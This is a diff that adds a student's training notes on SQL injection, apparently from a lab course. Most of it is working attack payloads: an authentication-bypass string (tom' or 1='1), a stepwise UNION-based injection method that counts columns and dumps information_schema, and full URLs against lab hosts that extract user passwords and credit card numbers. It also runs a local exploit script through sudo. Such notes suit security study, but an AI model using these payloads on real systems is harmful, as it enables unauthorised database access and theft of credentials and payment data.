@@ -1,0 +1,103 @@
+Day 3 Notes
+
+a\',1);#
+
+sudo ./inventory.exe <<< $(python ~/exploit.py
+
+
+Database --> Tables --> Columns --> Rows
+
+mariadb
+
+status;
+
+3306 default port for databases
+
+show databases;
+
+
+use session;
+
+show tables;
+
+user/userinfo should be cheked first
+
+describe user;
+
+
+select * from user;
+
+select id, name,pass from user;
+
+select name, id, pass
+
+Default three databases
+-Information_schema = provides access to database metadata. 
+-Peformance_schema = mysql server execution at a low level (monioring)
+-mysql = system database that contains tables that store information required by mysql server.
+
+
+select 1,2,3 from database.table
+-select id,name,pass from session.user;
+
+Golden Statement
+select table_schema,table_name,column_name from information_schema.columns
+
+SELECT id FROM users WHERE name='$tom' or 1='1' AND pass='tom' or 1='1';
+
+10.50.15.101
+
+sql method
+interact normally
+test via post tom' or 1='1(test via get)
+(test via get)
+	F12 ( change post to get under method in the F12 method.
+http://10.208.50.61/login.php?username=
+
+
+Blind Injection
+http://10.208.50.61/login.php?select=4 or 1=1 (Keep trying changing select = 1 to 2, 2to 3 etc).
+http://10.208.50.61/login.php?select=4 or union select 1,2,3,4  
+http://10.208.50.61/login.php?select=4 or union select 1,2,3,@@version (keep adding on 1,2,3,4 till pop
+once pop replace last with@@version)
+select table_schema,table_name,column_name from information_schema.columns
+(add the number of columns detected to the column name so for our example 4)
+select table_schema,table_name,column_name,4 from information_schema.columns
+
+
+Example
+4 columns
+Ford' or 1 ='1 (doesnt work)
+Audi' or 1 ='1 (works)
+Audi' union select 1,2,3,4
+Audi' union select 1,2,3,4,5# (find out its actually 5)
+Audi' union select 1,2,3,4,@@version#
+Audi' union select table_schema,2,table_name,column_name,5 from information_schema.columns#
+
+Audi' union select id,2,name,pass,5 from session.user#
+
+
+Example 2
+Three columns
+In url add in 2 or 1=1
+Test number of columns
+Default link: http://10.50.15.101/uniondemo.php?Selection=1&Submit=Submit
+http://10.50.15.101/uniondemo.php?Selection=2 union select 1,2,3
+http://10.50.15.101/uniondemo.php?Selection=2%20union%20select%201,2,@@version
+http://10.50.15.101/uniondemo.php?Selection=2 union select table_schema,table_name,column_name from information_schema.columns
+http://10.50.15.101/uniondemo.php?Selection=2 union select id,name,pass from session.user
+
+
+union select 1,name,3 from siteusers.columns
+
+3 columns
+
+http://10.100.28.48/cases/productsCategory.php?category=1%20union%20select%201,2,3
+
+http://10.100.28.48/cases/productsCategory.php?category=1%20union%20select%201,2,3
+
+http://10.100.28.48/cases/productsCategory.php?category=1 union select username,password,id from sqlinjection.members
+
+http://10.100.28.48/cases/productsCategory.php?category=1 union select id,creditcard_number,date from sqlinjection.payments
+
+http://10.100.28.48/cases/productsCategory.php?category=1 union select mime,data,id from sqlinjection.share4
